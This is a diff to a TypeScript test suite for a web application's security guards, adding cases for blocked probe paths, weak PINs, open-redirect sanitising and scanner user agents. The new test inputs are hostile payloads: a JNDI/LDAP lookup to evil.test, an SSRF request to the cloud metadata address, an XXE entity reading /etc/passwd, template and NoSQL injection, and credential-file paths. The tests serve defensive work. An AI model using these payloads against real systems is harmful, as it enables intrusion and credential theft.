@@ -6,7 +6,9 @@ import {
   isBlockedProbePath,
   isBlockedScannerUserAgent,
   isBlockedSecurityHeader,
+  isWeakPin,
   sanitizeCsvCell,
+  sanitizeRedirectPath,
 } from "../security-guard";
 
 describe("web cybersecurity hardening guards", () => {
@@ -19,6 +21,11 @@ describe("web cybersecurity hardening guards", () => {
     expect(isBlockedProbePath("/backup.sql")).toBe(true);
     expect(isBlockedProbePath("/../../etc/passwd")).toBe(true);
     expect(isBlockedProbePath("/%2e%2e/secret")).toBe(true);
+    expect(isBlockedProbePath("/.aws/credentials")).toBe(true);
+    expect(isBlockedProbePath("/.ssh/id_rsa")).toBe(true);
+    expect(isBlockedProbePath("/backup.zip")).toBe(true);
+    expect(isBlockedProbePath("/server-status")).toBe(true);
+    expect(isBlockedProbePath("/upload-keystore.jks")).toBe(true);
 
     expect(isBlockedProbePath("/")).toBe(false);
     expect(isBlockedProbePath("/download")).toBe(false);
@@ -73,15 +80,37 @@ describe("web cybersecurity hardening guards", () => {
     expect(isBlockedAttackQuery("?q=1/**/UNION/**/SELECT/**/1")).toBe(true);
     expect(isBlockedAttackQuery("?next=<script>alert(1)</script>")).toBe(true);
     expect(isBlockedAttackQuery("?file=/etc/passwd")).toBe(true);
+    expect(isBlockedAttackQuery("?q=${jndi:ldap://evil.test/a}")).toBe(true);
+    expect(isBlockedAttackQuery("?q={{7*7}}")).toBe(true);
+    expect(isBlockedAttackQuery("?filter[$ne]=1")).toBe(true);
+    expect(isBlockedAttackQuery("?url=http://169.254.169.254/latest/meta-data/")).toBe(true);
+    expect(isBlockedAttackQuery("?xml=<!ENTITY xxe SYSTEM 'file:///etc/passwd'>")).toBe(true);
     expect(isBlockedAttackQuery("?code=abc123&type=recovery")).toBe(false);
 
     expect(isBlockedScannerUserAgent("sqlmap/1.8.2#stable")).toBe(true);
     expect(isBlockedScannerUserAgent("Nikto/2.1.6")).toBe(true);
     expect(isBlockedScannerUserAgent("Nuclei - Open-source project")).toBe(true);
+    expect(isBlockedScannerUserAgent("ffuf/2.1.0")).toBe(true);
     expect(
       isBlockedScannerUserAgent(
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/128.0.0.0",
       ),
     ).toBe(false);
+  });
+
+  it("blocks external open-redirect targets and weak predictable 6-digit PINs", () => {
+    expect(sanitizeRedirectPath("/app")).toBe("/app");
+    expect(sanitizeRedirectPath("/download?tab=manual")).toBe("/download?tab=manual");
+    expect(sanitizeRedirectPath("https://evil.example/phish")).toBe("/app");
+    expect(sanitizeRedirectPath("//evil.example/phish")).toBe("/app");
+    expect(sanitizeRedirectPath("/\\evil.example")).toBe("/app");
+
+    expect(isWeakPin("000000")).toBe(true);
+    expect(isWeakPin("123456")).toBe(true);
+    expect(isWeakPin("654321")).toBe(true);
+    expect(isWeakPin("345678")).toBe(true);
+    expect(isWeakPin("121212")).toBe(true);
+    expect(isWeakPin("482917")).toBe(false);
+    expect(isWeakPin("739205")).toBe(false);
   });
 });
